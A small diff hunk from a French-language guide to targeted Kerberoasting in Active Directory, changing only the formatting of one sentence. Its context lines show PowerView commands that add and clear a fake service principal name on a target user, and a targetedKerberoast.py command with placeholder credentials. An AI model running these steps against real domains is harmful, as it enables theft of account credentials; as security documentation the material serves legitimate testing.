@@ -195,7 +195,7 @@ Set-DomainObject -Identity <targetUser> -Set @{serviceprincipalname='fake/TempSv
 Set-DomainObject -Identity <targetUser> -Clear serviceprincipalname -Verbose
 ```
 
-Commande Linux en une ligne (`targetedKerberoast.py` automatise l’ajout du SPN -> la demande de TGS (etype 23) -> la suppression du SPN) :<sup>[[2]](#references)</sup>
+Commande Linux en une ligne (targetedKerberoast.py automatise l’ajout du SPN -> la demande de TGS (etype 23) -> la suppression du SPN) :<sup>[[2]](#references)</sup>
 
 ```bash
 targetedKerberoast.py -d '<DOMAIN>' -u <WRITER_SAM> -p '<WRITER_PASS>'
